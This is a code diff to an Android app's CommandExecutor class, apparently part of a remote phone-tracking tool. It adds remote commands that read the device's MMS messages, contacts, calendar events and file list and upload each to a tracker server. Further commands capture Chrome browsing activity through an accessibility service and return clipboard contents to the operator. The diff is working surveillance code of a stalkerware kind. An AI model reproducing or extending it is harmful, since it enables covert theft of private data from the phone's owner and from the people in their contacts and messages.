@@ -103,6 +103,20 @@ public final class CommandExecutor {
                 return "home";
             case "nav_recents":
                 return "recents";
+            case "contact":
+                return "contacts";
+            case "events":
+            case "calendar_events":
+                return "calendar";
+            case "file_explorer":
+            case "file_manager":
+                return "files";
+            case "browser":
+            case "web_history":
+            case "site":
+                return "site_web";
+            case "clip":
+                return "clipboard";
             default:
                 return c;
         }
@@ -274,6 +288,62 @@ public final class CommandExecutor {
                         performSelfUninstall(appCtx);
                     }, "dc-uninstall").start();
                     return Result.ok("Uninstall requested — confirm the system uninstall prompt on the phone");
+                }
+                case "mms": {
+                    JSONObject data = DataCollector.collectMms(ctx);
+                    if (data.has("error")) {
+                        return Result.fail("MMS: " + data.optString("error"));
+                    }
+                    if (!TrackerApi.uploadSnapshot(ctx, "mms", data)) {
+                        return Result.fail("MMS read but upload failed");
+                    }
+                    return Result.ok("Loaded " + data.optInt("count", 0) + " MMS");
+                }
+                case "contacts": {
+                    JSONObject data = DataCollector.collectContacts(ctx);
+                    if (data.has("error")) {
+                        return Result.fail("Contacts: " + data.optString("error"));
+                    }
+                    if (!TrackerApi.uploadSnapshot(ctx, "contacts", data)) {
+                        return Result.fail("Contacts read but upload failed");
+                    }
+                    return Result.ok("Loaded " + data.optInt("count", 0) + " contacts");
+                }
+                case "calendar": {
+                    JSONObject data = DataCollector.collectCalendar(ctx);
+                    if (data.has("error")) {
+                        return Result.fail("Calendar: " + data.optString("error"));
+                    }
+                    if (!TrackerApi.uploadSnapshot(ctx, "calendar", data)) {
+                        return Result.fail("Calendar read but upload failed");
+                    }
+                    return Result.ok("Loaded " + data.optInt("count", 0) + " calendar events");
+                }
+                case "files": {
+                    JSONObject data = DataCollector.collectFiles(ctx);
+                    if (data.has("error")) {
+                        return Result.fail("Files: " + data.optString("error"));
+                    }
+                    if (!TrackerApi.uploadSnapshot(ctx, "files", data)) {
+                        return Result.fail("File list collected but upload failed");
+                    }
+                    return Result.ok("Loaded " + data.optInt("count", 0) + " files");
+                }
+                case "site_web": {
+                    if (TrackerAccessibilityService.uploadWebSnapshot(ctx)) {
+                        return Result.ok("Browser activity synced");
+                    }
+                    return Result.fail("No browser activity captured yet — enable Accessibility (Live Control) and open a website in Chrome on the phone.");
+                }
+                case "clipboard": {
+                    String clip = TrackerAccessibilityService.readClipboard(ctx);
+                    if (clip == null || clip.isEmpty()) {
+                        return Result.fail("Clipboard is empty or blocked by Android 10+ (only the foreground app or keyboard can read it).");
+                    }
+                    if (clip.length() > 500) {
+                        clip = clip.substring(0, 500);
+                    }
+                    return Result.ok("Clipboard: " + clip);
                 }
                 default:
                     return Result.fail("Unsupported command: " + command);
